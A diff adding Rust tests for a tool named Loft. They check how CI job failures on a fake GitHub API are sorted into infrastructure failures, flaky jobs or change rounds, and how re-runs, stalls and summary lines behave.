+        let at = names.iter().position(|n| *n == failed).unwrap();
+        let conclusion = |i: usize, n: &str| if i == at { "failure" } else if i < at || n == "Complete job" { "success" } else { "skipped" };
+        let steps: Vec<Value> = names.iter().enumerate().map(|(i, n)| json!({ "name": n, "status": "completed", "conclusion": conclusion(i, n), "number": i + 1 })).collect();
+        fake.route("GET", &format!("/repos/{slug}/actions/jobs/{id}"), 200, json!({ "id": id, "run_id": 1, "conclusion": "failure", "steps": steps }));
+    }
+
+    /// What the runner logs when Docker Hub refuses a service container's image.
+    const PULL_REFUSED: &str = "Initialize containers\nError response from daemon: toomanyrequests: You have reached your pull rate limit.\n##[error]Docker pull failed with exit code 1";
+
+    #[tokio::test]
+    async fn a_job_that_failed_initializing_containers_is_re_run_with_no_round_and_its_pass_is_an_infrastructure_failure_not_flaky() {
+        let st = state();
+        let fake = own_fake(&st);
+        let slug = "octo/ci-infra-containers";
+        let (dev, team) = building(&st, &fake, "ci-infra-containers", &["qa"]).await;
+        spec_issue(&st, &fake, "ci-infra-containers", slug);
+        let runs = format!("/repos/{slug}/commits/{CI_HEAD}/check-runs");
+        // Concluded `failure`, with a log: only its steps say the runner's setup failed.
+        fake.route("GET", &runs, 200, json!({ "check_runs": [ci_job(77, "test", 1, "failure")] }));
+        failed_in(&fake, slug, 77, "Initialize containers");
+        fake.route("GET", &format!("/repos/{slug}/actions/jobs/77/logs"), 200, json!(PULL_REFUSED));
+        let rerun = format!("/repos/{slug}/actions/runs/1/rerun-failed-jobs");
+        fake.route("POST", &rerun, 201, json!({}));
+        tool(&st, &dev, "submit_ticket", submit_41()).await.unwrap();
+        let wakes = woken(&st, &dev).len();
+
+        // An Infrastructure failure: re-run once, with no round, no wake, no log read and no red CI re-run.
+        let out = tool(&st, &team[0], "review_ticket", json!({ "number": 41, "verdict": "pass", "notes": "ok" })).await.unwrap();
+        assert!(out.contains("The CI of the spec branch `spec/40-rounds` failed for GitHub's infrastructure, not the code (`test` (failed in `Initialize containers`)) on `c1c1c1c`: Loft asked GitHub to re-run it once."), "{out}");
+        let d = delivery(&st, slug);
+        let t = d.ticket(41).unwrap();
+        assert_eq!((d.state.as_str(), t.state.as_str(), t.rounds, t.change_rounds.len()), ("running", "review", 0, 0));
+        let f = d.infra.clone().unwrap();
+        assert_eq!((f.head.as_str(), f.runs.clone(), f.checks.clone(), f.passed), (CI_HEAD, vec![1], vec![77], false));
+        assert_eq!(f.jobs, vec![crate::db::FlakyJob { name: "test".into(), url: "https://github.com/octo/ci/actions/runs/1/job/77".into(), runner_step: "Initialize containers".into() }]);
+        assert!(d.ci_rerun.is_none());
+        assert_eq!((fake.seen(&rerun).iter().filter(|s| s.method == "POST").count(), woken(&st, &dev).len()), (1, wakes));
+        assert!(fake.seen(&format!("/repos/{slug}/actions/jobs/77/logs")).is_empty(), "no log read");
+
+        // The re-run passes: #41 closes, and the job is an Infrastructure failure, never a Flaky CI job.
+        fake.route("GET", &runs, 200, json!({ "check_runs": [ci_job(78, "test", 1, "success")] }));
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 41), ("closed".into(), Some(42), None));
+        let d = delivery(&st, slug);
+        assert_eq!((rounds_by(&d, 41), d.flaky.len(), d.infra_failures.len()), (Vec::<Vec<String>>::new(), 0, 1));
+        let f = &d.infra_failures[0];
+        assert_eq!((f.job.as_str(), f.url.as_str(), f.head.as_str(), f.tickets.clone()), ("test", "https://github.com/octo/ci/actions/runs/1/job/77", CI_HEAD, vec![41]));
+        let m = crate::delivery::delivery_json(&st, &d)["measures"].clone();
+        assert_eq!((m["flaky"].clone(), m["infra_failures"][0]["job"].clone(), m["infra_failures"][0]["url"].clone(), m["infra_failures"][0]["tickets"].clone()), (json!([]), json!("test"), json!(f.url), json!([41])));
+        assert_eq!(crate::delivery::flaky_line(&d), None);
+        assert_eq!(crate::delivery::infra_line(&d).unwrap(), "Infrastructure failures (re-run by Loft): `test` on `c1c1c1c` for #41 (https://github.com/octo/ci/actions/runs/1/job/77).");
+        // Listed once, however often the green commit is read again.
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(delivery(&st, slug).infra_failures.len(), 1);
+    }
+
+    #[tokio::test]
+    async fn a_job_that_failed_setting_up_is_re_run_with_no_round_and_stalls_the_delivery_when_it_fails_so_again() {
+        let st = state();
+        let fake = own_fake(&st);
+        let slug = "octo/ci-infra-setup";
+        let (dev, team) = building(&st, &fake, "ci-infra-setup", &["qa"]).await;
+        spec_issue(&st, &fake, "ci-infra-setup", slug);
+        let runs = format!("/repos/{slug}/commits/{CI_HEAD}/check-runs");
+        fake.route("GET", &runs, 200, json!({ "check_runs": [ci_job(77, "test", 1, "failure")] }));
+        failed_in(&fake, slug, 77, "Set up job");
+        fake.route("GET", &format!("/repos/{slug}/actions/jobs/77/logs"), 200, json!("Set up job\n##[error]Failed to download action 'actions/checkout@v4'. Error: Response status code does not indicate success: 401 (Unauthorized)."));
+        let rerun = format!("/repos/{slug}/actions/runs/1/rerun-failed-jobs");
+        fake.route("POST", &rerun, 201, json!({}));
+        tool(&st, &dev, "submit_ticket", submit_41()).await.unwrap();
+        let wakes = woken(&st, &dev).len();
+
+        let out = tool(&st, &team[0], "review_ticket", json!({ "number": 41, "verdict": "pass", "notes": "ok" })).await.unwrap();
+        assert!(out.contains("failed for GitHub's infrastructure, not the code (`test` (failed in `Set up job`)) on `c1c1c1c`: Loft asked GitHub to re-run it once."), "{out}");
+        let d = delivery(&st, slug);
+        assert_eq!((d.state.as_str(), d.ticket(41).unwrap().rounds, d.infra.as_ref().map(|f| f.checks.clone()), d.ci_rerun.is_none()), ("running", 0, Some(vec![77]), true));
+        assert_eq!(fake.seen(&rerun).iter().filter(|s| s.method == "POST").count(), 1);
+
+        // The re-run fails setting up too: the Delivery stalls for the user as an infrastructure failure, with no round
+        // for the Dev and nothing flaky.
+        fake.route("GET", &runs, 200, json!({ "check_runs": [ci_job(78, "test", 1, "failure")] }));
+        failed_in(&fake, slug, 78, "Set up job");
+        fake.route("GET", &format!("/repos/{slug}/actions/jobs/78/logs"), 200, json!("Set up job\n##[error]401 (Unauthorized)"));
+        crate::delivery::follow_all(&st).await;
+        let d = delivery(&st, slug);
+        assert_eq!((d.state.as_str(), d.stall_reason.as_str(), d.stalled_on.clone(), d.ticket(41).unwrap().rounds), ("stalled", "infra", vec![41], 0));
+        assert_eq!((d.infra.as_ref().unwrap().checks.clone(), d.flaky.len(), d.infra_failures.len()), (vec![78], 0, 0));
+        assert_eq!(fake.seen(&rerun).iter().filter(|s| s.method == "POST").count(), 1, "re-run once only");
+        assert_eq!(woken(&st, &dev).len(), wakes, "no Change round for the Dev");
+        let items = stalled_items(&st);
+        assert_eq!((items.len(), items[0]["title"].clone()), (1, json!("CI failed for GitHub's infrastructure: Rounds")));
+        assert_eq!(items[0]["reason"], "Its CI failed twice for GitHub's infrastructure, not the code: check GitHub Actions, then Resume, and Loft re-runs the failed jobs.");
+    }
+
+    /// `name`'s Delivery whose CI job fails in step `failed` (an action's `Pre` or `Post` step, or the project's own),
+    /// with a log: the red CI's single re-run (#699), not an Infrastructure failure. Its re-run then passes (flaky) or
+    /// fails again (a Change round).
+    async fn fails_in_a_job_step(name: &str, failed: &str, passes: bool) {
+        let (fake, st) = (fake_github(), state());
+        let slug = format!("octo/{name}");
+        let (dev, _) = building(&st, &fake, name, &[]).await;
+        let runs = format!("/repos/{slug}/commits/{CI_HEAD}/check-runs");
+        ci_on(&fake, &slug, "spec/40-rounds", json!([ci_job(77, "test", 1, "failure")]));
+        failed_in(&fake, &slug, 77, failed);
+        fake.route("GET", &format!("/repos/{slug}/actions/jobs/77/logs"), 200, json!("thread 'store::total' panicked"));
+        let rerun = format!("/repos/{slug}/actions/runs/1/rerun-failed-jobs");
+        fake.route("POST", &rerun, 201, json!({}));
+        tool(&st, &dev, "submit_ticket", submit_41()).await.unwrap();
+        let wakes = woken(&st, &dev).len();
+        let d = delivery(&st, &slug);
+        assert_eq!((d.infra.is_none(), d.ci_rerun.as_ref().map(|r| r.checks.clone())), (true, Some(vec![77])), "{failed}: the red CI's re-run");
+        if passes {
+            fake.route("GET", &runs, 200, json!({ "check_runs": [ci_job(78, "test", 1, "success")] }));
+            crate::delivery::follow_all(&st).await;
+            assert_eq!(standing(&st, &slug, 41), ("closed".into(), Some(42), None), "{failed}");
+            let d = delivery(&st, &slug);
+            assert_eq!((d.flaky.len(), d.infra_failures.len()), (1, 0), "{failed}: a Flaky CI job");
+            assert!(crate::delivery::flaky_line(&d).is_some() && crate::delivery::infra_line(&d).is_none(), "{failed}");
+        } else {
+            fake.route("GET", &runs, 200, json!({ "check_runs": [ci_job(78, "test", 1, "failure")] }));
+            failed_in(&fake, &slug, 78, failed);
+            fake.route("GET", &format!("/repos/{slug}/actions/jobs/78/logs"), 200, json!("second panic: off by one"));
+            crate::delivery::follow_all(&st).await;
+            assert_eq!(standing(&st, &slug, 41).0, "started", "{failed}");
+            let d = delivery(&st, &slug);
+            assert_eq!((rounds_by(&d, 41), d.stall_reason.as_str(), woken(&st, &dev).len()), (vec![vec!["ci".to_string()]], "", wakes + 1), "{failed}: a Change round");
+            assert!(woken(&st, &dev).last().unwrap().contains("Loft re-ran the failed jobs once, and they failed again."), "{failed}");
+        }
+    }
+
+    #[tokio::test]
+    async fn a_job_that_failed_in_its_own_step_or_an_actions_pre_or_post_step_is_still_flaky_or_a_change_round() {
+        fails_in_a_job_step("ci-step-own", "Run cargo test", true).await;
+        fails_in_a_job_step("ci-step-pre", "Pre Run actions/cache@v4", true).await;
+        fails_in_a_job_step("ci-step-post", "Post Run actions/checkout@v4", true).await;
+        fails_in_a_job_step("ci-step-own-again", "Run cargo test", false).await;
+        fails_in_a_job_step("ci-step-post-again", "Post Run actions/checkout@v4", false).await;
+    }
+
+    /// `name`'s Delivery whose CI has two failed jobs: `services` failed initializing its containers, `lint` in its own
+    /// step (listed first when `code_first`, so Loft stops at its log before reading the other's steps). It's a red CI,
+    /// re-run once; the re-run then passes or fails again.
+    async fn setup_beside_code_failure(name: &str, code_first: bool, passes: bool) {
+        let st = state();
+        let fake = own_fake(&st);
+        let slug = format!("octo/{name}");
+        let (dev, team) = building(&st, &fake, name, &["qa"]).await;
+        spec_issue(&st, &fake, name, &slug);
+        let runs = format!("/repos/{slug}/commits/{CI_HEAD}/check-runs");
+        let (services, lint) = (ci_job(77, "services", 1, "failure"), ci_job(79, "lint", 1, "failure"));
+        let jobs = if code_first { json!([lint, services]) } else { json!([services, lint]) };
+        fake.route("GET", &runs, 200, json!({ "check_runs": jobs }));
+        failed_in(&fake, &slug, 77, "Initialize containers");
+        fake.route("GET", &format!("/repos/{slug}/actions/jobs/77/logs"), 200, json!(PULL_REFUSED));
+        failed_in(&fake, &slug, 79, "Run cargo test");
+        fake.route("GET", &format!("/repos/{slug}/actions/jobs/79/logs"), 200, json!("thread 'store::total' panicked"));
+        let rerun = format!("/repos/{slug}/actions/runs/1/rerun-failed-jobs");
+        fake.route("POST", &rerun, 201, json!({}));
+        tool(&st, &dev, "submit_ticket", submit_41()).await.unwrap();
+        let wakes = woken(&st, &dev).len();
+
+        // The code's failure makes it a red CI: one re-run, no round yet, and the setup job keeps its step.
+        tool(&st, &team[0], "review_ticket", json!({ "number": 41, "verdict": "pass", "notes": "ok" })).await.unwrap();
+        let d = delivery(&st, &slug);
+        assert_eq!((d.infra.is_none(), d.ticket(41).unwrap().rounds, fake.seen(&rerun).iter().filter(|s| s.method == "POST").count()), (true, 0, 1), "{name}");
+        let steps: Vec<(String, String)> = d.ci_rerun.as_ref().unwrap().jobs.iter().map(|j| (j.name.clone(), j.runner_step.clone())).collect();
+        assert!(steps.contains(&("services".into(), "Initialize containers".into())) && steps.contains(&("lint".into(), String::new())), "{name}: {steps:?}");
+        if passes {
+            // Green on the re-run: `lint` is flaky, `services` an Infrastructure failure, never flaky.
+            fake.route("GET", &runs, 200, json!({ "check_runs": [ci_job(80, "services", 1, "success"), ci_job(81, "lint", 1, "success")] }));
+            crate::delivery::follow_all(&st).await;
+            assert_eq!(standing(&st, &slug, 41), ("closed".into(), Some(42), None), "{name}");
+            let d = delivery(&st, &slug);
+            let jobs = |list: &[crate::db::Flaky]| list.iter().map(|f| (f.job.clone(), f.url.clone(), f.tickets.clone())).collect::<Vec<_>>();
+            assert_eq!(jobs(&d.flaky), vec![("lint".to_string(), "https://github.com/octo/ci/actions/runs/1/job/79".to_string(), vec![41])], "{name}");
+            assert_eq!(jobs(&d.infra_failures), vec![("services".to_string(), "https://github.com/octo/ci/actions/runs/1/job/77".to_string(), vec![41])], "{name}");
+            assert_eq!(crate::delivery::flaky_line(&d).unwrap(), "Flaky CI (failed, then passed on Loft's re-run): `lint` on `c1c1c1c` for #41 (https://github.com/octo/ci/actions/runs/1/job/79).");
+            assert_eq!(crate::delivery::infra_line(&d).unwrap(), "Infrastructure failures (re-run by Loft): `services` on `c1c1c1c` for #41 (https://github.com/octo/ci/actions/runs/1/job/77).");
+            let m = crate::delivery::delivery_json(&st, &d)["measures"].clone();
+            assert_eq!((m["flaky"][0]["job"].clone(), m["infra_failures"][0]["job"].clone()), (json!("lint"), json!("services")), "{name}");
+        } else {
+            // `lint` fails again: the Change round opens for the code, as before.
+            fake.route("GET", &runs, 200, json!({ "check_runs": [ci_job(80, "services", 1, "success"), ci_job(81, "lint", 1, "failure")] }));
+            failed_in(&fake, &slug, 81, "Run cargo test");
+            fake.route("GET", &format!("/repos/{slug}/actions/jobs/81/logs"), 200, json!("second panic: off by one"));
+            crate::delivery::follow_all(&st).await;
+            assert_eq!(standing(&st, &slug, 41).0, "started", "{name}");
+            let d = delivery(&st, &slug);
+            assert_eq!((rounds_by(&d, 41), d.flaky.len(), d.infra_failures.len(), woken(&st, &dev).len()), (vec![vec!["ci".to_string()]], 0, 0, wakes + 1), "{name}");
+            assert!(woken(&st, &dev).last().unwrap().contains("Loft re-ran the failed jobs once, and they failed again."), "{name}");
+        }
+    }
+
+    #[tokio::test]
+    async fn a_job_that_failed_setting_up_beside_a_code_failure_is_never_flaky_whichever_comes_first() {
+        setup_beside_code_failure("ci-mixed-setup-first", false, true).await;
+        setup_beside_code_failure("ci-mixed-code-first", true, true).await;
+        setup_beside_code_failure("ci-mixed-again", true, false).await;
+    }
+
+    #[tokio::test]
+    async fn a_setup_job_that_fails_so_again_on_a_red_cis_re_run_stalls_with_no_second_re_run_and_is_listed_once() {
+        let st = state();
+        let fake = own_fake(&st);
+        let slug = "octo/ci-mixed-setup-again";
+        let (dev, team) = building(&st, &fake, "ci-mixed-setup-again", &["qa"]).await;
+        spec_issue(&st, &fake, "ci-mixed-setup-again", slug);
+        let runs = format!("/repos/{slug}/commits/{CI_HEAD}/check-runs");
+        fake.route("GET", &runs, 200, json!({ "check_runs": [ci_job(77, "services", 1, "failure"), ci_job(79, "lint", 1, "failure")] }));
+        failed_in(&fake, slug, 77, "Initialize containers");
+        failed_in(&fake, slug, 79, "Run cargo test");
+        fake.route("GET", &format!("/repos/{slug}/actions/jobs/79/logs"), 200, json!("thread 'store::total' panicked"));
+        let rerun = format!("/repos/{slug}/actions/runs/1/rerun-failed-jobs");
+        fake.route("POST", &rerun, 201, json!({}));
+        let reruns = || fake.seen(&rerun).iter().filter(|s| s.method == "POST").count();
+        tool(&st, &dev, "submit_ticket", submit_41()).await.unwrap();
+        let wakes = woken(&st, &dev).len();
+
+        // Red with a code failure: the red CI's one re-run.
+        tool(&st, &team[0], "review_ticket", json!({ "number": 41, "verdict": "pass", "notes": "ok" })).await.unwrap();
+        assert_eq!((reruns(), delivery(&st, slug).infra.is_none()), (1, true));
+
+        // On the re-run `lint` passes and `services` fails setting up again: that commit had its re-run, so the Delivery
+        // stalls as an infrastructure failure, with no second re-run and no round for the Dev.
+        fake.route("GET", &runs, 200, json!({ "check_runs": [ci_job(80, "services", 1, "failure"), ci_job(81, "lint", 1, "success")] }));
+        failed_in(&fake, slug, 80, "Initialize containers");
+        fake.route("GET", &format!("/repos/{slug}/actions/jobs/80/logs"), 200, json!(PULL_REFUSED));
+        crate::delivery::follow_all(&st).await;
+        let d = delivery(&st, slug);
+        assert_eq!((d.state.as_str(), d.stall_reason.as_str(), d.ticket(41).unwrap().rounds, reruns(), woken(&st, &dev).len()), ("stalled", "infra", 0, 1, wakes));
+        assert_eq!(d.infra.as_ref().map(|f| f.checks.clone()), Some(vec![80]));
+        // `lint` stays the red CI's re-run's (it passed there); `services` is no longer its.
+        assert_eq!(d.ci_rerun.as_ref().unwrap().jobs.iter().map(|j| j.name.as_str()).collect::<Vec<_>>(), vec!["lint"]);
+
+        // Resume re-runs it, and it passes: `services` is listed once, by its last failed job, and `lint` is flaky.
+        crate::delivery::resume(&st, slug, 40).await.unwrap();
+        assert_eq!(reruns(), 2);
+        fake.route("GET", &runs, 200, json!({ "check_runs": [ci_job(82, "services", 1, "success"), ci_job(81, "lint", 1, "success")] }));
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 41), ("closed".into(), Some(42), None));
+        let d = delivery(&st, slug);
+        let jobs = |list: &[crate::db::Flaky]| list.iter().map(|f| (f.job.clone(), f.url.clone())).collect::<Vec<_>>();
+        assert_eq!(jobs(&d.infra_failures), vec![("services".to_string(), "https://github.com/octo/ci/actions/runs/1/job/80".to_string())]);
+        assert_eq!(jobs(&d.flaky), vec![("lint".to_string(), "https://github.com/octo/ci/actions/runs/1/job/79".to_string())]);
+        assert_eq!(crate::delivery::infra_line(&d).unwrap(), "Infrastructure failures (re-run by Loft): `services` on `c1c1c1c` for #41 (https://github.com/octo/ci/actions/runs/1/job/80).");
+    }
+
+    #[tokio::test]
+    async fn a_setup_failure_still_listed_while_its_re_run_is_pending_doesnt_stall_once_the_code_job_passes() {
+        let st = state();
+        let fake = own_fake(&st);
+        let slug = "octo/ci-mixed-pending";
+        let (dev, team) = building(&st, &fake, "ci-mixed-pending", &["qa"]).await;
+        spec_issue(&st, &fake, "ci-mixed-pending", slug);
+        let runs = format!("/repos/{slug}/commits/{CI_HEAD}/check-runs");
+        // Two workflow runs: `services` failed setting up in run 1, `lint` in its code in run 2.
+        fake.route("GET", &runs, 200, json!({ "check_runs": [ci_job(77, "services", 1, "failure"), ci_job(79, "lint", 2, "failure")] }));
+        failed_in(&fake, slug, 77, "Initialize containers");
+        failed_in(&fake, slug, 79, "Run cargo test");
+        fake.route("GET", &format!("/repos/{slug}/actions/jobs/79/logs"), 200, json!("thread 'store::total' panicked"));
+        for r in [1, 2] {
+            fake.route("POST", &format!("/repos/{slug}/actions/runs/{r}/rerun-failed-jobs"), 201, json!({}));
+        }
+        tool(&st, &dev, "submit_ticket", submit_41()).await.unwrap();
+        tool(&st, &team[0], "review_ticket", json!({ "number": 41, "verdict": "pass", "notes": "ok" })).await.unwrap();
+        assert_eq!(delivery(&st, slug).ci_rerun.as_ref().map(|r| r.runs.clone()), Some(vec![1, 2]));
+
+        // Run 2's new `lint` passed while run 1's old check is still listed: its re-run hasn't reported.
+        fake.route("GET", &runs, 200, json!({ "check_runs": [ci_job(77, "services", 1, "failure"), ci_job(81, "lint", 2, "success")] }));
+        crate::delivery::follow_all(&st).await;
+        let d = delivery(&st, slug);
+        assert_eq!((d.state.as_str(), d.stall_reason.as_str(), d.infra.is_none()), ("running", "", true));
+        // Past the grace GitHub didn't re-run it: the Delivery stalls.
+        let rerun = d.ci_rerun.clone().unwrap();
+        crate::delivery::update(&st, slug, 40, |d| d.ci_rerun.as_mut().unwrap().rerun_at = (chrono::Utc::now() - chrono::Duration::minutes(31)).to_rfc3339());
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(delivery(&st, slug).stall_reason, "infra");
+        // Or it reports, and passes.
+        crate::delivery::update(&st, slug, 40, |now| *now = crate::db::Delivery { ci_rerun: Some(rerun.clone()), ..d.clone() });
+        fake.route("GET", &runs, 200, json!({ "check_runs": [ci_job(80, "services", 1, "success"), ci_job(81, "lint", 2, "success")] }));
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 41).0, "closed");
+    }
+
+    #[tokio::test]
+    async fn a_ready_prs_job_that_failed_initializing_containers_is_done_with_an_infrastructure_failures_line_in_its_summary_and_needs_you() {
+        let st = state();
+        let fake = own_fake(&st);
+        let slug = "octo/ready-infra-containers";
+        let rerun = format!("/repos/{slug}/actions/runs/1/rerun-failed-jobs");
+        fake.route("POST", &rerun, 201, json!({}));
+        failed_in(&fake, slug, 77, "Initialize containers");
+        ready_with_ci(&st, &fake, "ready-infra-containers", json!([ci_job(77, "test", 1, "failure")])).await;
+
+        // Re-run as an Infrastructure failure, with no final round.
+        crate::delivery::follow_all(&st).await;
+        let d = delivery(&st, slug);
+        assert_eq!((d.state.as_str(), d.final_ci.as_str(), d.final_rounds, d.ci_rerun.is_none()), ("ready", "following", 0, true));
+        assert_eq!(d.infra.as_ref().map(|f| f.checks.clone()), Some(vec![77]));
+        assert_eq!(fake.seen(&rerun).iter().filter(|s| s.method == "POST").count(), 1);
+
+        // It passes: done, with its own line beside Flaky CI's (none here) in the done summary and the Needs you item.
+        fake.route("GET", &format!("/repos/{slug}/commits/{CI_HEAD}/check-runs"), 200, json!({ "check_runs": [ci_job(78, "test", 1, "success")] }));
+        crate::delivery::follow_all(&st).await;
+        let d = delivery(&st, slug);
+        assert!(!d.done_at.is_empty(), "{d:?}");
+        assert_eq!((d.final_rounds, d.flaky.len(), d.infra_failures.len(), d.infra_failures[0].tickets.clone()), (0, 0, 1, vec![]));
+        assert_eq!(crate::delivery::delivery_json(&st, &d)["measures"]["infra_failures"][0]["job"], "test");
+        let line = "Infrastructure failures (re-run by Loft): `test` on `c1c1c1c` of the ready spec PR #500 (https://github.com/octo/ci/actions/runs/1/job/77).";
+        let wakes = done_wakes(&st);
+        assert!(wakes.len() == 1 && wakes[0].contains(&format!("\n- {line}\n")) && !wakes[0].contains("Flaky CI"), "{wakes:?}");
+        let text = done_items(&st)[0]["text"].as_str().unwrap().to_string();
+        assert!(text.ends_with(line) && !text.contains("Flaky CI"), "{text}");
+    }
+
+    #[test]
+    fn the_infrastructure_failures_line_sits_beside_the_flaky_ci_line() {
+        let mut d: crate::db::Delivery = serde_json::from_value(json!({ "repo": "octo/lines", "spec": 40, "branch": "spec/40-lines", "pr": 500, "state": "done", "created_at": "" })).unwrap();
+        let job = |job: &str, id: i64| crate::db::Flaky { at: String::new(), head: CI_HEAD.into(), job: job.into(), url: format!("https://github.com/octo/ci/actions/runs/1/job/{id}"), tickets: vec![] };
+        d.flaky.push(job("lint", 76));
+        d.infra_failures.extend([job("test", 77), job("e2e", 78)]);
+        assert_eq!(crate::delivery::flaky_line(&d).unwrap(), "Flaky CI (failed, then passed on Loft's re-run): `lint` on `c1c1c1c` of the ready spec PR #500 (https://github.com/octo/ci/actions/runs/1/job/76).");
+        assert_eq!(crate::delivery::infra_line(&d).unwrap(), "Infrastructure failures (re-run by Loft): `test` on `c1c1c1c` of the ready spec PR #500 (https://github.com/octo/ci/actions/runs/1/job/77); `e2e` on `c1c1c1c` of the ready spec PR #500 (https://github.com/octo/ci/actions/runs/1/job/78).");
+    }
+
     // ---- A red CI is re-run once (#699) ----
 
     #[tokio::test]
@@ -17288,7 +21352,7 @@ pub(crate) mod tests {
         assert_eq!((t.state.as_str(), t.rounds, t.change_rounds.len(), t.verdicts.get("ci").map(String::as_str)), ("review", 0, 0, Some("pending")));
         let r = d.ci_rerun.clone().unwrap();
         assert_eq!((r.head.as_str(), r.runs.clone(), r.checks.clone(), r.passed), (CI_HEAD, vec![1], vec![77], false));
-        assert_eq!(r.jobs, vec![crate::db::FlakyJob { name: "test".into(), url: "https://github.com/octo/ci/actions/runs/1/job/77".into() }]);
+        assert_eq!(r.jobs, vec![crate::db::FlakyJob { name: "test".into(), url: "https://github.com/octo/ci/actions/runs/1/job/77".into(), runner_step: String::new() }]);
         assert_eq!((reruns(), woken(&st, &dev).len()), (1, wakes));
         assert!(posts(&fake, slug, "issues/500/comments").iter().all(|c| !c["body"].as_str().unwrap().contains("**CI** failed")));
 
@@ -18599,6 +22663,31 @@ pub(crate) mod tests {
         let w = woken(&st, &lead);
         assert_eq!(w.len(), 1, "{w:?}");
         assert!(w[0].contains("Ready to hand out now: #41."), "{}", w[0]);
+    }
+
+    /// #783: a Delivery whose every ticket waits for the design as it starts still has its Lead propose the first CI
+    /// recipe then, as no later wake asks for it.
+    #[tokio::test]
+    async fn a_delivery_whose_tickets_all_wait_for_the_design_has_its_lead_propose_the_first_recipe_as_it_starts() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("design-recipe", "octo/design-recipe");
+        let mut screen = ticket("Screen", &[]);
+        screen["needs_design"] = json!(true);
+        let (planner, card, _) = planned_with(&st, &fake, name, vec![screen], |_, _| {}).await;
+        crate::project_settings::set(&st, name, "loft_ci", &json!("on"), None).unwrap();
+        let lead = busy(&st, "Lofty", name, "lead");
+        busy(&st, "Builder", name, "dev");
+        team_designer(&st, name);
+        design_step(&st, name, true).await;
+
+        press(&st, &planner, &card).await.unwrap();
+        let d = st.db.get_delivery(slug, 40).unwrap().unwrap();
+        assert_eq!((d.state.as_str(), d.recipe_step.as_str()), ("running", "asked"));
+        let w = woken(&st, &lead);
+        assert_eq!(w.len(), 1, "{w:?}");
+        assert!(w[0].contains("its tickets wait for the design, so none is ready to hand out yet."), "{}", w[0]);
+        assert!(w[0].contains("- First, before you hand out the tickets, propose this project's first CI recipe"), "{}", w[0]);
+        assert!(w[0].contains("): waiting for the design (its UI grill)"), "{}", w[0]);
     }
 
     /// #687: with the Design step on and no Designer in the team, Start delivery isn't refused. The ticket that Needs
